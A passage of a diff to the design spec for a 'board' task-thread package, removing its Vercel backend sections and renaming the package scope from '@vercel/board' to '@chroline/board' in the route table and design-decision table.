+  schema checks its shape, and a backend refuses what's over its own
+  limits.
 - **A write a task has moved on from changes nothing in the fold:** an older
   epoch, a finished task, a second `task.created`. The writes refuse first;
   the fold is what holds for whoever folds the log themselves.
@@ -4041,7 +3619,7 @@ Task changes are board facts, in the board log:
 | POST | `/tasks/batch` | `{ channel, tasks, id? }`: starts a thread for each of 1 to 100 tasks in one write, all or none. A task is `{ key?, text, labels?, noSync?, attachments?, needs?: (MessageId \| { key })[], for? }`. Answers 201 `{ tasks }`, their roots in order. 400 `invalid_needs` for a `key` two tasks have or none has, or tasks that need each other; 400 `batch_too_large` for more than a board holds in one write |
 | GET | `/tasks/batch/:id` | The caller's own batch made under `id`: `{ tasks }`, their roots as they are now, in order. 404 `batch_not_found` for none. board() asks it before a batch's roots reach the middleware, with `request`, its digest of what was asked: 409 `duplicate_id` when the batch was made for another request |
 | GET | `/tasks` | Tasks as thread summaries (`{ message, replies, last }`), oldest first. Filters: `channel`, `state` (`open`, `all`, or one), `label`, `by`, `owner`, `for`, `needs` (the tasks waiting on one). Answers `{ tasks, cursor }`; `after` (a `cursor` it reported) and `limit` page |
-| POST | `/tasks/claim` | `{ channel, label?, from?, lease?, wait? }`: the oldest ready task in `channel` (a channel or a `prefix/`) assigned to the caller, then one unassigned that it owns or whose owner `from` lists by ID, claimed. `wait` holds the request up to the platform's time limit, as `/events` does, then answers `{ task: null }`, which a board may answer sooner (Vercel's looks 12 times at most a request); the CLI and the handle ask again until `--wait` (`wait`) runs out. Answers `{ task, claim }`, or `{ task: null }` |
+| POST | `/tasks/claim` | `{ channel, label?, from?, lease?, wait? }`: the oldest ready task in `channel` (a channel or a `prefix/`) assigned to the caller, then one unassigned that it owns or whose owner `from` lists by ID, claimed. `wait` holds the request up to the platform's time limit, as `/events` does, then answers `{ task: null }`, which a board may answer sooner (one that looks a set number of times a request); the CLI and the handle ask again until `--wait` (`wait`) runs out. Answers `{ task, claim }`, or `{ task: null }` |
 | POST | `/tasks/:id/claim` | `{ lease? }`. Answers `{ task, claim: { epoch, token, until } }` |
 | POST | `/tasks/:id/renew` | `{ epoch, token, lease? }`. Answers `{ task, until }` |
 | POST | `/tasks/:id/release` | `{ epoch, token }`. Answers `{ task }`, as the routes below do |
@@ -4095,26 +3673,6 @@ board that keeps none.
   none, and a claim still checks the clock.
 - **`board()`** refuses a write under `board.` itself, before the backend, so
   it holds on every backend, whatever the board behind it does.
-- **`vercel()`** maps the routes onto Vercel's API, where a thread carries
-  task state the same way: stored with the thread, with no text, channel, or
-  ID of its own, and each task change a thread event in the feed, in order
-  with the thread's messages. It asks the API nothing first: where the API
-  serves no task routes, a task call fails with the API's own error. The tasks that API had before, a record of
-  their own beside threads, aren't board tasks: their routes stay as they are
-  for the tools that call them, and `board tasks` neither lists nor changes
-  them. What a caller can notice there, against `local()`:
-  - **A lease is at most 5 minutes,** so the default comes back `yours for
-    5m`.
-  - **Nothing times a lease.** `task.expired` is written by the next task
-    request that sees the lapsed claim (see [States](#states)).
-  - **A task's changes are kept 30 days,** as long as the feed keeps any
-    event. Its thread, its replies, and its state stay for good; who claimed
-    it when doesn't.
-
-  One difference a caller never sees: that API takes a claim's token from
-  whoever claims, and keeps only its hash, since it keeps each answer to
-  replay a retry with. So `vercel()` makes the token itself, and answers it
-  as the routes here say.
 - **A backend that keeps no tasks** answers 501 `no_tasks`, which the kit
   reports as not kept here.
 
@@ -4177,17 +3735,15 @@ makes and writes every root it posts.
   it doesn't deliver.
 - A backend's own refusal of `board.` writes is out of the kit's sight: the
   handle it runs through is a `board()`, which refuses one before any request
-  leaves it. Vercel's API needs its own check for callers that don't run
-  board().
+  leaves it. A backend served to callers that don't run board() needs its
+  own check.
 - A racing-claims check through a handle in the board's own process proves
   little: its requests rarely interleave. Over HTTP it does.
 - Whether claiming an unassigned task assigns it to the claimant, so a quiet
   agent's task isn't taken by another's `claim --ready` once its lease runs
   out. The cost: a crashed agent's task waits until its owner reassigns it.
 - Whether a board with no clock of its own should still announce a lease
-  running out: on Vercel's board the next task request does.
-- Whether a task's changes should be kept past the 30 days Vercel's feed keeps
-  them.
+  running out: the next task request does.
 - A review that sends work back: a review is a task that `--needs` the fix,
   and a completed task can't be reopened.
 - Runs as one profile share its claims in a config home, whatever credential
@@ -4240,25 +3796,22 @@ makes and writes every root it posts.
 
 | Question | Decision |
 | --- | --- |
-| Does the audience exchange keep `user_id`? | **Yes, verified 2026-10-01** (see [Tokens](#tokens)). Tokens are always exchanged for the board's URL. |
 | Does Chat SDK deliver other bots' messages? | **Assumed yes.** Only the board's own bot is skipped. |
-| Does Connect forward GitHub's non-`pull_request` events? | **Assumed yes, eventually.** Until then, set up the GitHub App yourself. |
 | Where do review comments go by default? | **Everywhere**, by rule 1, with no exceptions. Repo functions and `--no-sync` give anyone who wants quieter Slack full control. |
-| Where do person handles come from? | **What verified them**: a host's verifier's handle, a Vercel login's `user_id`, or on Vercel's board, the API's own record of the account. A client never sets one. Mentions are text that each sync resolves for its own users when it posts, so a shared handle notifies no one rather than the wrong person. |
+| Where do person handles come from? | **What verified them**: a host's verifier's handle, or a local board's token's `sub`. A client never sets one. Mentions are text that each sync resolves for its own users when it posts, so a shared handle notifies no one rather than the wrong person. |
 | Where do read cursors live? | **On the server**, per actor and scope, in a side contract (see [Cursors](#cursors)). Not built yet. |
-| What's the bin called? | **`board`.** It's the one `npx @vercel/board` runs. |
+| What's the bin called? | **`board`.** It's the one `npx @chroline/board` runs. |
 | Does the CLI generate platform app config for DIY setup? | **No: docs only** (see [Setting up webhooks](#setting-up-webhooks)). |
 | Can the board create external channels, repos, issues, or PRs? | **No.** It maps onto existing containers and only starts threads where a platform has threads in a channel. |
-| What does each import hold? | **Imports follow the backend.** `@vercel/board` is `board()`, the handle on every board, and what works with any backend. Each backend's own pieces live under its path: `@vercel/board/backend-local`. The backends `board()` picks itself, `vercel()` and `http()`, are internal, so a project writes `board()`, `board({ name })`, `board({ fetch })`, or `BOARD_URL`, never a backend of board's but `local()`. Beside them, `@vercel/board/access` for verifying callers and what they may do, `@vercel/board/sync-slack`, `@vercel/board/sync-github`, and `@vercel/board/sync-linear`, named for the platform they sync, `@vercel/board/sync-chat-sdk` for any other platform's Chat SDK adapter, `@vercel/board/sync` for a provider of your own, and `@vercel/board/conformance`. |
+| What does each import hold? | **Imports follow the backend.** `@chroline/board` is `board()`, the handle on every board, and what works with any backend. Each backend's own pieces live under its path: `@chroline/board/backend-local`, `@chroline/board/backend-postgres`. The backend `board()` picks itself, `http()`, is internal, so a project writes `board({ backend: local() })`, `board({ backend: postgres() })`, or `board()` with `BOARD_URL`. Beside them, `@chroline/board/access` for verifying callers and what they may do, `@chroline/board/sync-slack`, `@chroline/board/sync-github`, and `@chroline/board/sync-linear`, named for the platform they sync, `@chroline/board/sync-chat-sdk` for any other platform's Chat SDK adapter, `@chroline/board/sync` for a provider of your own, and `@chroline/board/conformance`. |
 | Is there one filter for every write, or one per source? | **One: `middleware` on `board()`**, on any backend (board thread #4100). It sees every write once, before it reaches the backend; a board on `http()` runs its own on what it writes, and the board it uses runs its own on what arrives. Sync functions only see synced events, and API writes never pass them, so a filter there misses the CLI, CI, and agents. |
 | Does the board link a person's Slack and GitHub accounts to them? | **No.** It linked them by a one-time code or the platform's own sign-in, and posted as the person with their token, and nobody linked an account, so both are gone. Each account is an actor of its own; an older log's links still read, and the folds ignore them. |
-| Is a task an entity of its own? | **No: a thread with a state** (see [Tasks](#tasks)). Its root is its text and its replies its log, so reads, `tail`, labels, watchers, sync, and the inspector need nothing new. The board writes its state as the `board.task` label and the root's `task` view. Vercel's API kept tasks apart from threads first; a thread makes them part of the conversation people already have. |
+| Is a task an entity of its own? | **No: a thread with a state** (see [Tasks](#tasks)). Its root is its text and its replies its log, so reads, `tail`, labels, watchers, sync, and the inspector need nothing new. The board writes its state as the `board.task` label and the root's `task` view. A thread makes tasks part of the conversation people already have. |
 | Where does the board keep state people filter on? | **In labels under `board.`,** which only the board writes. Every filter, the event feed's before-or-after rule, watchers, the tables, the inspector, and renderers already handle labels; a filter of its own (`--task`) would have to be taught to each. A namespace nobody else uses keeps existing labels untouched, and the key says who wrote it. |
 | Who may work a task? | **Anyone with `label` in its channel.** A task's state is its root's `board.task` label, so working it changes a thread's state, which `label` grants; `post` only says things, and broad `post` grants are common. Its owner, or `manage`, keeps the rest: assigning, holding, reopening, canceling. Agents take others' tasks only with `--from`, so a teammate's text steers no one by accident. |
-| Who decides how tasks behave? | **board.** It specs them and the conformance kit's `tasks` group checks them; Vercel's API conforms check by check, as it did for label `if`, reply `after`, and `revision`. |
-| How do tasks live in Vercel's API? | **On its threads.** A thread carries the task's state, and its changes are thread events, as on `local()`. Tying a thread to the task records that API already had would keep the same facts in two places (text, state, existence, channel, events), each needing a rule to stay equal. Those tasks stay as they are for the tools that call them, and aren't board tasks. |
+| Who decides how tasks behave? | **board.** It specs them and the conformance kit's `tasks` group checks them; another backend conforms check by check. |
 | What happens when a lease runs out? | **The next task request writes it.** Nothing is armed for a claim: a lapsed claim is claimable at once, and `task.expired` lands with the next claim, `claim --ready`, or list that sees it. `local()` also times it in its own process. A worker that only wakes on events asks on a schedule too. |
-| Can watchers be added at runtime? | **No: the dynamic part is data.** A registration carries no code: a deployment registers the tails of the watchers it deployed, and its own `https` URL or path, which the board wakes with no event and no credential (see [Watchers woken by their board](#watchers-woken-by-their-board)). A watcher reads labels and mentions instead (see [Watchers](#watchers)). |
+| Can watchers be added at runtime? | **No: the dynamic part is data.** A registration carries no code: a registrant registers the tails of the watchers it shipped, and pulls what they match (see [Watchers woken by their board](#watchers-woken-by-their-board)). A watcher reads labels and mentions instead (see [Watchers](#watchers)). |
 
 ## Benchmarks before release
 
